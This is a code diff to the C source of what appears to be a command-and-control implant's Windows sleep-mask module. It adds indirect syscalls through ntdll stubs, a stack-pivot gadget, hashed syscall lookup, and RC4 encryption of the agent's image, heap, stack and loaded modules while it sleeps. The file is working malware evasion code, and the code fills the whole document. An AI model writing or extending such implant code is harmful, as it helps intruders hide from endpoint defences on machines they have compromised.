@@ -3,19 +3,24 @@
  *
  * Follows the Ekko sleep-mask design used by Havoc's SleepObf: a timer-queue
  * thread captures its own context, then a chain of NtContinue callbacks calls
- * VirtualProtect, SystemFunction032 (RC4), WaitForSingleObject and SetEvent
- * entirely from system DLL code. The main thread is blocked in
- * WaitForSingleObject while the agent image, tracked heap blocks and the
- * calling thread's committed stack are encrypted, so no agent code executes
- * until the chain has decrypted and restored every page. This matches the
- * stack and heap encryption Brute Ratel documents for its sleeping threads.
+ * NtProtectVirtualMemory, SystemFunction032 (RC4), NtWaitForSingleObject and
+ * NtSetEvent from system code. On x64 Windows the native calls enter the
+ * kernel through the `syscall; ret` instruction inside their own ntdll stub
+ * and return to the timer dispatcher through a `pop rsp; ret` gadget, so no
+ * agent image code executes while masked. If a clean stub or restore gadget
+ * is unavailable, the chain falls back to the kernel32 and advapi32 entry
+ * points. The main thread is blocked in WaitForSingleObject while the agent
+ * image, tracked heap blocks and the calling thread's committed stack are
+ * encrypted, so no agent code executes until the chain has decrypted and
+ * restored every page. This matches the stack and heap encryption Brute Ratel
+ * documents for its sleeping threads.
  *
  * The allocations containing code and data are found by VirtualQuery on a
- * function in the image and on the API table, covering PE executables, DLLs,
- * PICO containers and loaders that map code and data separately. The stack
- * allocation is found from a local variable and masked from its lowest
- * committed region to the allocation end. The per-region original protections
- * are restored after decryption.
+ * function in the image and on the API table, plus the live in-memory PE module
+ * registry, covering PE executables, DLLs, PICO containers and loaders that
+ * map code and data separately. The stack allocation is found from a local
+ * variable and masked from its lowest committed region to the allocation end.
+ * The per-region original protections are restored after decryption.
  *
  * Timer callbacks are created inactive and armed only after every operation is
  * queued, so a timer-queue allocation failure cannot leave a partially armed
@@ -33,6 +38,7 @@
 #include "api.h"
 #include "api_hash.h"
 #include "heap.h"
+#include "image.h"
 #include "ndll.h"
 #include "sleepmask.h"
 #include "sleepmask_layout.h"
@@ -40,6 +46,7 @@
 
 #include <windows.h>
 
+#include <stddef.h>
 #include <stdint.h>
 #include <string.h>
 
@@ -66,6 +73,36 @@ typedef struct {
 } sm_heap_ctx;
 
 /*
+ * One indirect-syscall callback. NtContinue starts the ntdll stub's syscall
+ * instruction with RSP at `restore`: [RSP] is the stub's `ret` target, [RSP +
+ * 0x28] is the fifth argument, and the `pop rsp; ret` gadget at [RSP] pivots
+ * to `pivot`, whose return slot is the captured timer-dispatcher address.
+ */
+typedef struct {
+  _Alignas(16) uint64_t pad;
+  uint64_t restore;
+  uint64_t pivot;
+  uint64_t shadow[3];
+  uint64_t arg5;
+  uintptr_t arg_base;
+  size_t arg_size;
+  uint64_t tail;
+} sm_syscall_frame;
+
+_Static_assert(offsetof(sm_syscall_frame, restore) == 8u,
+               "syscall frame return slot");
+_Static_assert(offsetof(sm_syscall_frame, pivot) == 16u,
+               "syscall frame restore stack");
+_Static_assert(offsetof(sm_syscall_frame, arg5) == 48u,
+               "syscall frame fifth argument");
+_Static_assert(offsetof(sm_syscall_frame, arg_base) == 56u,
+               "syscall frame base slot");
+_Static_assert(offsetof(sm_syscall_frame, arg_size) == 64u,
+               "syscall frame size slot");
+_Static_assert(sizeof(sm_syscall_frame) % 16u == 0u,
+               "syscall frame stride keeps stack alignment");
+
+/*
  * Timer-chain state lives in a separate untracked allocation so the main
  * thread's stack can be encrypted while it waits. The chain runs on a timer
  * thread and reads only this block, never the masked stack.
@@ -77,8 +114,21 @@ typedef struct {
   sm_heap_ctx heap_ctx;
   CONTEXT captured;
   CONTEXT ops[C2_SM_MAX_OPS];
+  _Alignas(16) sm_syscall_frame frames[C2_SM_MAX_OPS];
   DWORD old_protect;
+  LARGE_INTEGER wait_timeout;
 } sm_control;
+
+typedef struct {
+  int available;
+  void *restore;
+  uint32_t protect_ssn;
+  uint32_t wait_ssn;
+  uint32_t set_event_ssn;
+  void *protect_rip;
+  void *wait_rip;
+  void *set_event_rip;
+} sm_syscalls;
 
 _Static_assert(sizeof(void *) == sizeof(WAITORTIMERCALLBACK),
                "timer callback pointers must match object pointer size");
@@ -113,6 +163,132 @@ static int sm_add_op(CONTEXT *ops, size_t *count, const CONTEXT *base,
   op->R9 = (DWORD64)r9;
   (*count)++;
   return 0;
+}
+
+static int sm_claim_syscall(sm_control *ctl, size_t *count, const CONTEXT *base,
+                            void *restore, void *rip, uint32_t ssn,
+                            sm_syscall_frame **frame_out, CONTEXT **op_out) {
+  if (ctl == NULL || count == NULL || base == NULL || restore == NULL ||
+      rip == NULL || frame_out == NULL || op_out == NULL ||
+      base->Rsp <= sizeof(uint64_t) || *count >= C2_SM_MAX_OPS)
+    return -1;
+  sm_syscall_frame *frame = &ctl->frames[*count];
+  CONTEXT *op = &ctl->ops[*count];
+  c2_secure_zero(frame, sizeof(*frame));
+  frame->restore = (uint64_t)(uintptr_t)restore;
+  frame->pivot = (uint64_t)base->Rsp - sizeof(uint64_t);
+  memcpy(op, base, sizeof(*op));
+  op->Rip = (DWORD64)(uintptr_t)rip;
+  op->Rsp = (DWORD64)(uintptr_t)((uint8_t *)frame + sizeof(uint64_t));
+  op->Rax = (DWORD64)ssn;
+  op->Rcx = 0;
+  op->R10 = 0;
+  op->Rdx = 0;
+  op->R8 = 0;
+  op->R9 = 0;
+  op->R11 = 0;
+  (*count)++;
+  *frame_out = frame;
+  *op_out = op;
+  return 0;
+}
+
+static int sm_add_syscall(sm_control *ctl, size_t *count, const CONTEXT *base,
+                          const sm_syscalls *sc, void *rip, uint32_t ssn,
+                          uint64_t a1, uint64_t a2, uint64_t a3, uint64_t a4) {
+  sm_syscall_frame *frame = NULL;
+  CONTEXT *op = NULL;
+  if (sc == NULL || sc->restore == NULL)
+    return -1;
+  if (sm_claim_syscall(ctl, count, base, sc->restore, rip, ssn, &frame, &op) !=
+      0)
+    return -1;
+  (void)frame;
+  op->R10 = (DWORD64)a1;
+  op->Rdx = (DWORD64)a2;
+  op->R8 = (DWORD64)a3;
+  op->R9 = (DWORD64)a4;
+  return 0;
+}
+
+static int sm_add_protect_syscall(sm_control *ctl, size_t *count,
+                                  const CONTEXT *base, const sm_syscalls *sc,
+                                  uintptr_t base_addr, size_t size,
+                                  uint32_t protect) {
+  sm_syscall_frame *frame = NULL;
+  CONTEXT *op = NULL;
+  if (sc == NULL || sc->restore == NULL || sc->protect_rip == NULL)
+    return -1;
+  if (sm_claim_syscall(ctl, count, base, sc->restore, sc->protect_rip,
+                       sc->protect_ssn, &frame, &op) != 0)
+    return -1;
+  frame->arg5 = (uint64_t)(uintptr_t)&ctl->old_protect;
+  frame->arg_base = base_addr;
+  frame->arg_size = size;
+  op->R10 = (DWORD64)(uintptr_t)(HANDLE)-1;
+  op->Rdx = (DWORD64)(uintptr_t)&frame->arg_base;
+  op->R8 = (DWORD64)(uintptr_t)&frame->arg_size;
+  op->R9 = (DWORD64)protect;
+  return 0;
+}
+
+static void sm_resolve_syscalls(sm_syscalls *sc) {
+  if (sc == NULL)
+    return;
+  c2_secure_zero(sc, sizeof(*sc));
+  if (c2_win_syscall_lookup(C2_HASH_NTPROTECTVIRTUALMEMORY, &sc->protect_ssn,
+                            &sc->protect_rip) != 0 ||
+      c2_win_syscall_lookup(C2_HASH_NTWAITFORSINGLEOBJECT, &sc->wait_ssn,
+                            &sc->wait_rip) != 0 ||
+      c2_win_syscall_lookup(C2_HASH_NTSETEVENT, &sc->set_event_ssn,
+                            &sc->set_event_rip) != 0)
+    return;
+  sc->restore = c2_win_syscall_restore_gadget();
+  if (sc->restore == NULL)
+    return;
+  sc->available = 1;
+}
+
+static int sm_add_protect_op(sm_control *ctl, size_t *count,
+                             const CONTEXT *base, const sm_syscalls *sc,
+                             uintptr_t base_addr, size_t size,
+                             uint32_t protect) {
+  if (ctl == NULL || count == NULL || base == NULL || sc == NULL)
+    return -1;
+  if (sc->available)
+    return sm_add_protect_syscall(ctl, count, base, sc, base_addr, size,
+                                  protect);
+  return sm_add_op(ctl->ops, count, base, (void *)c2_wa.virtual_protect,
+                   (uint64_t)base_addr, (uint64_t)size, (uint64_t)protect,
+                   (uint64_t)(uintptr_t)&ctl->old_protect);
+}
+
+static int sm_add_wait_op(sm_control *ctl, size_t *count, const CONTEXT *base,
+                          const sm_syscalls *sc, HANDLE handle,
+                          uint32_t milliseconds) {
+  if (ctl == NULL || count == NULL || base == NULL || sc == NULL)
+    return -1;
+  if (sc->available) {
+    ctl->wait_timeout.QuadPart = -(LONGLONG)milliseconds * 10000;
+    return sm_add_syscall(ctl, count, base, sc, sc->wait_rip, sc->wait_ssn,
+                          (uint64_t)(uintptr_t)handle, 0,
+                          (uint64_t)(uintptr_t)&ctl->wait_timeout, 0);
+  }
+  return sm_add_op(ctl->ops, count, base, (void *)c2_wa.wait_for_single_object,
+                   (uint64_t)(uintptr_t)handle, (uint64_t)milliseconds, 0, 0);
+}
+
+static int sm_add_set_event_op(sm_control *ctl, size_t *count,
+                               const CONTEXT *base, const sm_syscalls *sc,
+                               HANDLE handle) {
+  if (ctl == NULL || count == NULL || base == NULL || sc == NULL)
+    return -1;
+  if (sc->available)
+    return sm_add_syscall(ctl, count, base, sc, sc->set_event_rip,
+                          sc->set_event_ssn, (uint64_t)(uintptr_t)handle, 0, 0,
+                          0);
+  return sm_add_op(ctl->ops, count, base, (void *)c2_wa.set_event,
+                   (uint64_t)(uintptr_t)handle, 0, 0, 0);
 }
 
 static int sm_add_allocation(c2_sm_layout *layout, uintptr_t anchor) {
@@ -292,6 +468,10 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
       system_function032 == NULL)
     return -1;
 
+  sm_syscalls syscalls;
+  sm_resolve_syscalls(&syscalls);
+  uint32_t sleep_ms = c2_sm_sleep_ms(seconds);
+
   c2_sm_region regions[C2_SM_MAX_REGIONS];
   c2_sm_alloc allocs[C2_SM_MAX_ALLOCS];
   c2_sm_layout layout;
@@ -301,6 +481,14 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
           0 ||
       sm_add_allocation(&layout, (uintptr_t)(void *)&c2_wa) != 0)
     return -1;
+  uintptr_t modules[C2_SM_MAX_ALLOCS];
+  size_t module_count = 0;
+  if (c2_win_module_bases(modules, C2_SM_MAX_ALLOCS, &module_count) != 0)
+    return -1;
+  for (size_t i = 0; i < module_count; i++) {
+    if (sm_add_allocation(&layout, modules[i]) != 0)
+      return -1;
+  }
   /* The main thread's stack is encrypted alongside the image and heap, so
    * secrets on the stack are not readable while the agent sleeps. */
   volatile uintptr_t stack_anchor = 0;
@@ -380,20 +568,17 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
 
   size_t op_count = 0;
   for (size_t i = 0; i < layout.alloc_count; i++) {
-    if (sm_add_op(
-            ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.virtual_protect,
-            (uint64_t)layout.allocs[i].base, (uint64_t)layout.allocs[i].size,
-            PAGE_READWRITE, (uint64_t)(uintptr_t)&ctl->old_protect) != 0 ||
+    if (sm_add_protect_op(ctl, &op_count, &ctl->captured, &syscalls,
+                          layout.allocs[i].base, layout.allocs[i].size,
+                          PAGE_READWRITE) != 0 ||
         sm_add_op(ctl->ops, &op_count, &ctl->captured,
                   (void *)system_function032,
                   (uint64_t)(uintptr_t)&ctl->imgs[i],
                   (uint64_t)(uintptr_t)&ctl->k, 0, 0) != 0)
       goto cleanup;
   }
-  if (sm_add_op(ctl->ops, &op_count, &ctl->captured,
-                (void *)c2_wa.wait_for_single_object,
-                (uint64_t)(uintptr_t)h_delay, (uint64_t)c2_sm_sleep_ms(seconds),
-                0, 0) != 0)
+  if (sm_add_wait_op(ctl, &op_count, &ctl->captured, &syscalls, h_delay,
+                     sleep_ms) != 0)
     goto cleanup;
   for (size_t i = 0; i < layout.alloc_count; i++) {
     if (sm_add_op(ctl->ops, &op_count, &ctl->captured,
@@ -403,15 +588,13 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
       goto cleanup;
   }
   for (size_t i = 0; i < layout.region_count; i++) {
-    if (sm_add_op(
-            ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.virtual_protect,
-            (uint64_t)layout.regions[i].base, (uint64_t)layout.regions[i].size,
-            (uint64_t)layout.regions[i].protect,
-            (uint64_t)(uintptr_t)&ctl->old_protect) != 0)
+    if (sm_add_protect_op(ctl, &op_count, &ctl->captured, &syscalls,
+                          layout.regions[i].base, layout.regions[i].size,
+                          layout.regions[i].protect) != 0)
       goto cleanup;
   }
-  if (sm_add_op(ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.set_event,
-                (uint64_t)(uintptr_t)h_wake, 0, 0, 0) != 0 ||
+  if (sm_add_set_event_op(ctl, &op_count, &ctl->captured, &syscalls, h_wake) !=
+          0 ||
       op_count != required_ops)
     goto cleanup;
 
